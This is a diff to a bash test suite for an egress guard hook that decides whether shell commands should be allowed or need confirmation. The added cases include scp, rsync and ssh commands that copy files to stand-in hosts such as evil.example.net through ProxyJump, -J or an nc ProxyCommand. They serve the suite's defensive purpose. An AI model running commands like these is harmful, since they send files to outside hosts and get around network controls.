@@ -5,6 +5,7 @@ set -u
 HOOK="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)/guard-egress.sh"
 PASS=0; FAIL=0
 TMP=$(mktemp -d) || { echo "test-guard-egress: cannot create a temporary directory" >&2; exit 1; }; trap 'rm -rf "$TMP"' EXIT
+[[ -n "$TMP" && -d "$TMP" && "$TMP" != / ]] || exit 1 # never carry on with an empty or root path
 cat > "$TMP/allow.txt" <<'EOF'
 github.com
 api.github.com
@@ -53,12 +54,17 @@ for c in 'scp f evil.example.net.:/tmp/' 'scp f evil.example.net\:/tmp/' 'scp f 
          'rsync -a f evil.example.net.::mod' '(scp f evil.example.net:/x)' 'x=$(scp f evil.example.net:/x)' \
          '`rsync -a f evil.example.net::m`' 'scp f [2001:db8::1]:/tmp' 'scp f user@[2001:db8::1]:/tmp' \
          'scp -J jump.evil.net f box.example.com:/x' 'scp -Jjump.evil.net f box.example.com:/x' '/usr/bin/scp f evil.example.net:/x' \
-         'sudo rsync -a f evil.example.net:/x'; do
+         'sudo rsync -a f evil.example.net:/x' 'scp -o ProxyJump=jump.evil.net f box.example.com:/x' \
+         "scp -o 'ProxyJump jump.evil.net' f box.example.com:/x" 'scp -oProxyJump=jump.evil.net f box.example.com:/x' \
+         "scp -o 'ProxyCommand nc %h %p' f box.example.com:/x" "rsync -a -e 'ssh -J jump.evil.net' f box.example.com:/x" \
+         "rsync -a --rsh='ssh -o ProxyJump=jump.evil.net' f box.example.com:/x" 'ssh -J jump.evil.net box.example.com' \
+         'ssh -o ProxyJump=jump.evil.net box.example.com'; do
   [[ "$(decision "$(bash_ "$c")")" == ask ]] && ok "$c → ask" || bad "missed: $c"
 done
 # Option values and local paths are not hosts
 for c in "rsync -a --exclude 'cache:*' ./a ./b" "rsync -a --exclude 'me@cache:x' ./a ./b" 'rsync -a -e ssh ./a ./b' 'scp a.txt box.example.com.:/tmp/' \
-         "scp -o 'ProxyCommand none' a.txt box.example.com:/tmp/"; do
+         "scp -o 'ProxyCommand none' a.txt box.example.com:/tmp/" 'scp -o ProxyJump=box.example.com a.txt box.example.com:/tmp/' \
+         "rsync -a -e 'ssh -p 2222' ./a box.example.com:/x"; do
   [[ "$(decision "$(bash_ "$c")")" == allow ]] && ok "$c → allow" || bad "false ask: $c"
 done
 # A wildcard is never expanded: the guard answers at once instead of walking the filesystem.
